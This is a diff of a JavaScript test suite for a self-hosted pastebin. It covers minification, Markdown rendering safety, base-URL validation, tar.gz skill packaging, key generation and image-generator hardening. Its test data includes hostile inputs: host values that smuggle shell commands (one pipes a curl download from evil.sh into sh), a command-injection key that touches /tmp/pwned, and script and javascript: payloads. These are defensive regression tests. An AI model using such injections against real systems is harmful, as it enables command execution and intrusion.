@@ -1,23 +1,66 @@
 var assert = require('assert');
 var fs = require('fs');
+var os = require('os');
+var path = require('path');
+var zlib = require('zlib');
 var UglifyJS = require('uglify-js');
 var CleanCSS = require('clean-css');
 var markdown = require('./static/markdown.js');
+var baseUrlUtil = require('./lib/base_url.js');
+var tarGzUtil = require('./lib/tar_gz.js');
+var llmsSkill = require('./lib/llms_skill.js');
+var KeyGenerator = require('./lib/key_generator.js');
+var ImageGenerator = require('./lib/image_generator.js');
 
-console.log('1. Testing ES5 UglifyJS 2.6.0 & CleanCSS minification...');
-['./static/markdown.js', './static/application.js'].forEach(function(file) {
-  var minified = UglifyJS.minify(file);
-  assert(minified && typeof minified.code === 'string' && minified.code.length > 100, 'Minification failed for ' + file);
-  var dest = file.replace(/\.js$/, '.min.js');
-  fs.writeFileSync(dest, minified.code, 'utf8');
-  console.log('   Verified & wrote ' + dest + ' (' + minified.code.length + ' bytes)');
+console.log('1. Testing UglifyJS v3 (ES5/Qt5WebKit safe) & CleanCSS v5 minification of all static assets...');
+var UGLIFY_ES5_OPTIONS = {
+  webkit: true,
+  compress: {
+    arrows: false,
+    templates: false,
+    varify: true
+  },
+  output: {
+    ascii_only: true,
+    webkit: true
+  }
+};
+var ES5_NO_ARROW_FILES = {
+  'application.js': true,
+  'markdown.js': true,
+  'activate-power-mode.js': true
+};
+var staticDir = path.join(__dirname, 'static');
+var staticEntries = fs.readdirSync(staticDir);
+
+staticEntries.forEach(function(item) {
+  if (item.slice(-3) === '.js' && item.slice(-7) !== '.min.js') {
+    var srcPath = path.join(staticDir, item);
+    var src = fs.readFileSync(srcPath, 'utf8');
+    var minified = UglifyJS.minify(src, UGLIFY_ES5_OPTIONS);
+    assert(!minified.error, 'JS minification failed for ' + item + ': ' + (minified.error && minified.error.message));
+    assert(minified && typeof minified.code === 'string' && minified.code.length > 50, 'Empty JS minification for ' + item);
+    if (ES5_NO_ARROW_FILES[item]) {
+      assert(minified.code.indexOf('=>') === -1, 'Minified ' + item + ' must not contain ES6 arrow functions');
+    }
+    var dest = path.join(staticDir, item.slice(0, -3) + '.min.js');
+    fs.writeFileSync(dest, minified.code, 'utf8');
+    console.log('   Verified & wrote static/' + path.basename(dest) + ' (' + minified.code.length + ' bytes)');
+  }
 });
 
-var cssSource = fs.readFileSync('./static/application.css', 'utf8');
-var minifiedCss = new CleanCSS().minify(cssSource).styles;
-assert(minifiedCss && minifiedCss.length > 100, 'CSS minification failed');
-fs.writeFileSync('./static/application.min.css', minifiedCss, 'utf8');
-console.log('   Verified & wrote ./static/application.min.css (' + minifiedCss.length + ' bytes)');
+staticEntries.forEach(function(item) {
+  if (item.slice(-4) === '.css' && item.slice(-8) !== '.min.css') {
+    var srcPath = path.join(staticDir, item);
+    var cssSource = fs.readFileSync(srcPath, 'utf8');
+    var cssResult = new CleanCSS().minify(cssSource);
+    assert(!cssResult.errors || cssResult.errors.length === 0, 'CSS minification failed for ' + item + ': ' + cssResult.errors.join('; '));
+    assert(cssResult.styles && cssResult.styles.length > 50, 'Empty CSS minification for ' + item);
+    var dest = path.join(staticDir, item.slice(0, -4) + '.min.css');
+    fs.writeFileSync(dest, cssResult.styles, 'utf8');
+    console.log('   Verified & wrote static/' + path.basename(dest) + ' (' + cssResult.styles.length + ' bytes)');
+  }
+});
 
 console.log('2. Testing Markdown heuristic detector...');
 var samplePaste = [
@@ -102,7 +145,6 @@ assert.strictEqual(markdown.detect(tomlFmDoc).isMarkdown, true, 'Markdown with B
 
 console.log('3. Testing Token-to-DOM renderer & Zero-Execution security invariants...');
 
-// Minimal spec-compliant Mock DOM to verify exact DOM node construction and attributes
 function MockNode(nodeType, tagName) {
   this.nodeType = nodeType;
   this.tagName = tagName ? tagName.toUpperCase() : null;
@@ -177,7 +219,6 @@ global.document = {
   createDocumentFragment: function() { return new MockNode(11, '#fragment'); }
 };
 
-// Re-require markdown with Mock DOM attached
 delete require.cache[require.resolve('./static/markdown.js')];
 var domMarkdown = require('./static/markdown.js');
 
@@ -213,7 +254,6 @@ var hostilePayload = [
 var root = global.document.createElement('div');
 domMarkdown.render(hostilePayload, root);
 
-// Traverse all nodes in rendered tree and assert security invariants
 var forbiddenTags = ['SCRIPT', 'SVG', 'IMG', 'IFRAME', 'OBJECT', 'EMBED', 'STYLE', 'LINK', 'META', 'BASE', 'FORM'];
 var allElements = [];
 function collectElements(node) {
@@ -342,7 +382,6 @@ assert.deepStrictEqual(fmLinks, ['https://hackedyour.info/about'], 'Only safe ht
 assert(fmRoot.textContent.indexOf('<script>alert(1)</script>') !== -1, 'Hostile script in front matter must render as literal text');
 assert(fmRoot.textContent.indexOf('javascript:alert(1)') !== -1, 'javascript: URL in front matter must degrade to literal text');
 
-// Single-line front matter regression test (must not render Setext H2)
 var singleLineFmRoot = global.document.createElement('div');
 domMarkdown.render('---\ntitle: Single Line\n---\n\nParagraph body.', singleLineFmRoot);
 var singleFmElements = [];
@@ -365,7 +404,6 @@ assert.strictEqual(
   'Single-key front matter must render .md-frontmatter'
 );
 
-// 500KB unclosed front matter anti-ReDoS / performance check
 var hugeUnclosed = '---\ntitle: huge\n' + new Array(500001).join('a');
 var t0 = Date.now();
 var hugeDetect = domMarkdown.detect(hugeUnclosed);
@@ -375,11 +413,199 @@ var elapsedMs = Date.now() - t0;
 assert.strictEqual(hugeDetect.isMarkdown, false, '500KB unclosed --- payload must not detect as Markdown');
 assert(elapsedMs < 300, '500KB unclosed --- payload took too long (' + elapsedMs + 'ms)');
 
+var deepQuote = new Array(2000).join('> ') + 'deep text';
+var deepQuoteRoot = global.document.createElement('div');
+domMarkdown.render(deepQuote, deepQuoteRoot);
+assert(deepQuoteRoot.textContent.indexOf('deep text') !== -1, 'Deeply nested blockquote must render without stack overflow');
+
 console.log('5. Testing Dockerfile & CI workflow Node2Shell (CVE-2026-111497) mitigation...');
 var dockerfileSource = fs.readFileSync('./Dockerfile', 'utf8');
 assert(/^FROM\s+node:22-bookworm-slim/m.test(dockerfileSource), 'Dockerfile must use node:22-bookworm-slim to mitigate CVE-2026-111497 (Node2Shell)');
 assert(!/node:20/i.test(dockerfileSource), 'Dockerfile must not use EOL unpatched Node 20');
+assert(/ENTRYPOINT\s+\["\/usr\/bin\/tini",\s*"--"\]/.test(dockerfileSource), 'Dockerfile must use tini as PID 1');
 var workflowSource = fs.readFileSync('./.github/workflows/build-and-publish.yml', 'utf8');
 assert(/node-version:\s*['"]?22['"]?/i.test(workflowSource), 'CI workflow must use Node 22');
 
-console.log('All Markdown heuristic, DOM rendering, and Zero-Execution security tests PASSED!');
+console.log('6. Testing base_url.js strict host/proto validation and fallback invariants...');
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: { host: 'hackedyour.info', 'x-forwarded-proto': 'https' } }, { port: 7777 }).baseUrl,
+  'https://hackedyour.info'
+);
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: { host: 'hackedyour.info:443', 'x-forwarded-proto': 'https' } }, { port: 7777 }).baseUrl,
+  'https://hackedyour.info'
+);
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: { host: '192.168.1.107:80' } }, { port: 7777 }).baseUrl,
+  'http://192.168.1.107'
+);
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: { host: '192.168.1.107:7777' } }, { port: 7777 }).baseUrl,
+  'http://192.168.1.107:7777'
+);
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: { host: '[::1]:7777' } }, { port: 7777 }).baseUrl,
+  'http://[::1]:7777'
+);
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: { host: 'localhost:7777', 'x-forwarded-host': 'evil.example' } }, { port: 7777 }).baseUrl,
+  'http://localhost:7777'
+);
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: { host: 'localhost:7777', 'x-forwarded-proto': 'javascript' } }, { port: 7777 }).baseUrl,
+  'http://localhost:7777'
+);
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: { host: 'localhost:7777', 'x-forwarded-proto': 'https://evil.com' } }, { port: 7777 }).baseUrl,
+  'http://localhost:7777'
+);
+
+var hostileHosts = [
+  'evil.com;curl evil.sh|sh',
+  '$(whoami).evil.com',
+  '`id`.evil.com',
+  "a.com'$(id)'",
+  'a.com](https://evil.com)',
+  'user:pass@evil.com',
+  '0.0.0.0:7777',
+  'host:99999',
+  'host:0',
+  'bad..host',
+  '-leading.com',
+  'a'.repeat(260),
+  '999.999.999.999',
+  '[::]:7777',
+  '[::ffff:127.0.0.1]:7777',
+  '[0:0:0:0:0:ffff:7f00:1]:7777'
+];
+hostileHosts.forEach(function(h) {
+  var res = baseUrlUtil.resolveBaseUrl(
+    { headers: { host: h }, socket: { localAddress: '192.168.1.107', localPort: 7777 } },
+    { port: 7777 }
+  );
+  assert.strictEqual(res.baseUrl, 'http://<Domain or IP>:<port>', 'Hostile host was not rejected: ' + h + ' (got ' + res.baseUrl + ')');
+  assert.strictEqual(res.isFallback, true);
+  assert(res.baseUrl.indexOf('192.168.1.107') === -1, 'Internal localAddress leaked on hostile header: ' + h);
+});
+
+// Missing Host header uses non-loopback socket.localAddress, else fallback
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: {}, socket: { localAddress: '192.168.1.107', localPort: 7777 } }, { port: 7777 }).baseUrl,
+  'http://192.168.1.107:7777'
+);
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: {}, socket: { localAddress: '::ffff:10.0.0.5', localPort: 8080 } }, { port: 7777 }).baseUrl,
+  'http://10.0.0.5:8080'
+);
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: {}, socket: { localAddress: '127.0.0.1', localPort: 7777 } }, { port: 7777 }).baseUrl,
+  'http://<Domain or IP>:<port>'
+);
+assert.strictEqual(
+  baseUrlUtil.resolveBaseUrl({ headers: {}, socket: {} }, { port: 7777 }).baseUrl,
+  'http://<Domain or IP>:<port>'
+);
+
+console.log('7. Testing tar_gz.js POSIX ustar archive and llms_skill.js rendering...');
+var sampleSkill = llmsSkill.renderSkillMd('https://hackedyour.info', { maxLength: 5000000 });
+var sampleLlms = llmsSkill.renderLlmsTxt('https://hackedyour.info', { maxLength: 5000000 });
+var fallbackLlms = llmsSkill.renderLlmsTxt('http://<Domain or IP>:<port>', { maxLength: 5000000 });
+assert(sampleSkill.indexOf('name: pastebin') !== -1, 'SKILL.md missing name frontmatter');
+assert(sampleSkill.indexOf('description:') !== -1, 'SKILL.md missing description frontmatter');
+assert(sampleSkill.indexOf("--data-binary") !== -1, 'SKILL.md must use --data-binary');
+assert(sampleSkill.indexOf("'https://hackedyour.info/documents'") !== -1, 'SKILL.md must single-quote URL');
+assert(sampleLlms.indexOf("'https://hackedyour.info/documents'") !== -1, 'llms.txt must single-quote URL');
+assert(sampleLlms.indexOf('/skill.tar.gz') !== -1, 'llms.txt must reference skill.tar.gz');
+assert(fallbackLlms.indexOf("'http://<Domain or IP>:<port>/documents'") !== -1, 'llms.txt fallback missing placeholder');
+assert(sampleSkill.indexOf('\u2014') === -1 && sampleSkill.indexOf('\u2013') === -1, 'SKILL.md must not contain em/en dashes');
+assert(sampleLlms.indexOf('\u2014') === -1 && sampleLlms.indexOf('\u2013') === -1, 'llms.txt must not contain em/en dashes');
+
+var tarGzBuf = tarGzUtil.buildSkillTarGz(sampleSkill);
+var tarBuf = zlib.gunzipSync(tarGzBuf);
+assert.strictEqual(tarBuf.length % 512, 0, 'Tar buffer must be multiple of 512 bytes');
+assert.strictEqual(tarBuf.slice(0, 9).toString('utf8'), 'pastebin/', 'First tar entry must be pastebin/');
+assert.strictEqual(tarBuf.slice(156, 157).toString('ascii'), '5', 'First tar entry must be directory');
+assert.strictEqual(tarBuf.slice(257, 263).toString('ascii'), 'ustar\0', 'Tar magic must be ustar');
+var fileHeader = tarBuf.slice(512, 1024);
+assert.strictEqual(fileHeader.slice(0, 17).toString('utf8'), 'pastebin/SKILL.md', 'Second tar entry must be pastebin/SKILL.md');
+assert.strictEqual(fileHeader.slice(156, 157).toString('ascii'), '0', 'Second tar entry must be regular file');
+var recordedSize = parseInt(fileHeader.slice(124, 135).toString('ascii').replace(/\0/g, ''), 8);
+assert.strictEqual(recordedSize, Buffer.byteLength(sampleSkill, 'utf8'), 'Tar entry size must match UTF-8 byte length');
+assert.strictEqual(tarBuf.slice(1024, 1024 + recordedSize).toString('utf8'), sampleSkill, 'Extracted SKILL.md must match byte-for-byte');
+
+console.log('8. Testing key_generator.js CSPRNG & image_generator.js security invariants...');
+var kgSource = fs.readFileSync('./lib/key_generator.js', 'utf8');
+assert(kgSource.indexOf('Math.random') === -1, 'key_generator.js must not use Math.random');
+assert(kgSource.indexOf('crypto.randomInt') !== -1, 'key_generator.js must use crypto.randomInt');
+var kg = new KeyGenerator();
+var seenKeys = Object.create(null);
+for (var k = 0; k < 1000; k++) {
+  var generated = kg.createKey(16);
+  assert(/^[A-Za-z0-9]{16}$/.test(generated), 'Generated key format invalid: ' + generated);
+  assert(!seenKeys[generated], 'Duplicate key generated');
+  seenKeys[generated] = true;
+}
+
+var igSource = fs.readFileSync('./lib/image_generator.js', 'utf8');
+var mpSource = fs.readFileSync('./lib/make_picture.js', 'utf8');
+assert(!/\bexec\s*\(/.test(igSource) && !/\bexec\s*\(/.test(mpSource), 'Image generator must not use shell exec()');
+assert(igSource.indexOf('shell: true') === -1 && mpSource.indexOf('shell: true') === -1, 'Image generator must not set shell: true');
+assert(igSource.indexOf('--java=off') === -1, 'cutycapt must not pass --java=off (prefix-matches --javascript in Bookworm)');
+assert(igSource.indexOf('--javascript=on') !== -1, 'cutycapt must explicitly pass --javascript=on');
+
+var spawnCount = 0;
+var fakeImagesDir = fs.mkdtempSync(path.join(os.tmpdir(), 'pastebin-img-test-'));
+var fakeGen = new ImageGenerator({
+  port: 7777,
+  imagesDir: fakeImagesDir,
+  enabled: true,
+  maxConcurrency: 1,
+  maxQueueSize: 2,
+  logger: { info: function() {}, warn: function() {}, error: function() {} },
+  spawnFn: function() {
+    spawnCount++;
+    return {
+      pid: 99999,
+      stdout: null,
+      stderr: null,
+      on: function() {},
+      kill: function() {}
+    };
+  }
+});
+Promise.all([
+  fakeGen.enqueue("'; touch /tmp/pwned; '"),
+  fakeGen.enqueue('../evil'),
+  fakeGen.enqueue('a/b')
+]).then(function(invalidResults) {
+  assert.deepStrictEqual(invalidResults, [false, false, false], 'Hostile keys must be rejected immediately');
+  assert.strictEqual(spawnCount, 0, 'Hostile keys must not spawn child processes');
+  assert(!fs.existsSync('/tmp/pwned'), 'Command injection marker must not exist');
+
+  // Queue bound test (maxQueueSize = 2)
+  fakeGen.enqueue('validKey1');
+  fakeGen.enqueue('validKey2');
+  return fakeGen.enqueue('validKey3').then(function(dropped) {
+    assert.strictEqual(dropped, false, 'Overflow job exceeding maxQueueSize must be dropped');
+    fakeGen.shutdown();
+    try { fs.rmSync(fakeImagesDir, { recursive: true, force: true }); } catch (e) {}
+
+    console.log('9. Testing zero-CDN frontend & CSP hygiene...');
+    var indexHtml = fs.readFileSync('./static/index.html', 'utf8');
+    var appJs = fs.readFileSync('./static/application.js', 'utf8');
+    assert(indexHtml.indexOf('ajax.googleapis.com') === -1, 'index.html must not load external Google CDN');
+    var scriptTagRe = /<script\b([^>]*)>([\s\S]*?)<\/script>/gi;
+    var sMatch;
+    while ((sMatch = scriptTagRe.exec(indexHtml)) !== null) {
+      assert(/\bsrc=/i.test(sMatch[1]), 'Every <script> tag in index.html must use src=');
+      assert(sMatch[2].trim() === '', 'index.html must not contain inline script bodies');
+    }
+    assert(appJs.indexOf('.html(') === -1, 'application.js must not contain jQuery .html() sink');
+    assert(appJs.indexOf('innerHTML') === -1, 'application.js must not contain innerHTML');
+
+    console.log('All Markdown, security, base_url, tar_gz, llms_skill, key_generator, image_generator, and frontend tests PASSED!');
+  });
+}).catch(function(err) {
+  console.error(err);
+  process.exit(1);
+});
